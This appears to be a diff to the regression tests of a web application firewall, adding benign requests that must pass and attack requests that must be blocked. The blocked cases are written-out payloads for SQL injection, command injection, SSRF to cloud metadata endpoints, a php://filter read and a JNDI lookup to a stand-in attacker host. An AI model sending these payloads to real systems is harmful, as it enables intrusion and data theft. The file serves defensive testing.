@@ -189,9 +189,35 @@ func TestBypassRegression_BenignTrafficNotBlocked(t *testing.T) {
 		{Method: "POST", Path: "/api/comments", BodyText: `{"comment":"please avoid <script> in prose"}`, BodyJSON: []byte(`{"comment":"please avoid <script> in prose"}`)},
 		{Method: "POST", Path: "/api/comments", BodyText: `{"comment":"use -- to separate thoughts"}`, BodyJSON: []byte(`{"comment":"use -- to separate thoughts"}`)},
 		{Method: "POST", Path: "/api/comments", BodyText: `{"path":"../../utils"}`, BodyJSON: []byte(`{"path":"../../utils"}`)},
+		{Method: "GET", Path: "/search", RawQuery: "q=$(USD)"},
+		{Method: "POST", Path: "/api/comments", BodyText: "note=`npm install`", ContentType: "application/x-www-form-urlencoded"},
+		{Method: "GET", Path: "/search", RawQuery: "q=a+||+b"},
+		{Method: "GET", Path: "/search", RawQuery: "q=x+&&+y"},
+		{Method: "POST", Path: "/api/comments", BodyText: `{"comment":"Sleep (8 hours)"}`, BodyJSON: []byte(`{"comment":"Sleep (8 hours)"}`)},
+		{Method: "POST", Path: "/api/comments", BodyText: `{"comment":"Do not read /etc/passwd in examples"}`, BodyJSON: []byte(`{"comment":"Do not read /etc/passwd in examples"}`)},
 	}
 	for i, req := range cases {
 		t.Run(fmt.Sprintf("case-%d", i), func(t *testing.T) { assertAllowed(t, req) })
+	}
+}
+
+func TestBypassRegression_FormEncodedAndExtraCases(t *testing.T) {
+	cases := []struct {
+		name string
+		req  rules.Request
+		rule string
+	}{
+		{name: "form_encoded_union_plus", req: rules.Request{Method: "POST", Path: "/login", ContentType: "application/x-www-form-urlencoded", BodyText: "id=1+UNION+SELECT+password+FROM+users"}, rule: "sqli-union-select"},
+		{name: "or_1_like_1", req: rules.Request{Method: "GET", Path: "/search", RawQuery: "id=1+OR+1+LIKE+1"}, rule: "sqli-common-patterns"},
+		{name: "order_by", req: rules.Request{Method: "GET", Path: "/search", RawQuery: "id=1+ORDER+BY+3"}, rule: "sqli-common-patterns"},
+		{name: "pipe_id", req: rules.Request{Method: "GET", Path: "/run", RawQuery: "cmd=x|id"}, rule: "sqli-common-patterns"},
+		{name: "ssrf_localhost", req: rules.Request{Method: "GET", Path: "/fetch", RawQuery: "url=http://localhost:8080/admin"}, rule: "ssrf-metadata-endpoint"},
+		{name: "ssrf_metadata_google_internal", req: rules.Request{Method: "GET", Path: "/fetch", RawQuery: "url=http://metadata.google.internal/computeMetadata/v1/"}, rule: "ssrf-metadata-endpoint"},
+		{name: "ssrf_php_filter", req: rules.Request{Method: "GET", Path: "/fetch", RawQuery: "url=php://filter/convert.base64-encode/resource=index.php"}, rule: "ssrf-dangerous-scheme"},
+		{name: "jndi", req: rules.Request{Method: "GET", Path: "/search", RawQuery: "q=${jndi:ldap://evil.example/a}"}, rule: "ssrf-dangerous-scheme"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) { assertBlocked(t, tc.req, tc.rule) })
 	}
 }
 
